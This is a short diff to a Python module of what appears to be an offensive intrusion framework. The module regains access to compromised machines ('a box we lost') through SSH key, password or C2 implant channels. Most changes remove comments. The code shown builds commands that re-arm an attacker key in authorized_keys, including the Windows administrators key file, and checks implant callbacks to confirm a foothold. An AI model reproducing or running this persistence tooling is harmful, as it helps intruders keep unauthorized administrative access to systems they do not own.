@@ -1,5 +1,3 @@
-"""reestablish — get back onto a box we lost, cheapest mechanism first."""
-
 import shlex
 from pathlib import Path
 
@@ -15,7 +13,6 @@ MAX_KEY_USERS = 5
 
 REARM_MARKER = "TLALOC_REARM"
 
-# Windows admin logins read ONE key list, whoever the account is.
 WINDOWS_KEY_PATH = r"$env:ProgramData\ssh\administrators_authorized_keys"
 
 MECHANISMS = ("key", "password", "c2")
@@ -67,7 +64,6 @@ def recovery_material(ctx, ip):
 
 
 def live_channel(ctx, ip, box_id=None):
-    """Liveness = a callback row with a fresh `seen_at`; same evidence rule as task_channel."""
     if ctx.c2 is None:
         return None, None
     from .implant_channel import box_id_for
@@ -104,8 +100,7 @@ def linux_key_path(user):
 
 
 def rearm_command(windows, user, pub):
-    """Runs in the agent, not via cmd.exe (no winexec wrap); COPIES the key file before
-    the append so the undo is a copy, not a hand-edited deletion."""
+    """Runs in the agent, not via cmd.exe (no winexec wrap); COPIES the key file before the append so the undo is a copy, not a hand-edited deletion."""
     if windows:
         path = WINDOWS_KEY_PATH
         cmd = (f'Copy-Item -Path "{path}" -Destination "{path}{KEY_BACKUP_SUFFIX}" '
@@ -177,8 +172,7 @@ class Reestablish(Effect):
 
         outcome = self._by_channel(ctx, ip, windows)
         if outcome.ok or outcome.installed:
-            # The box changed (key re-armed): the record must survive even when the
-            # foothold itself was not proven.
+            # The box changed (key re-armed): the record must survive even when the foothold itself was not proven.
             return outcome
         failures.append(f"c2: {outcome.detail}")
         return Result(False, f"{ip}: no path back onto the box — " + "; ".join(failures),
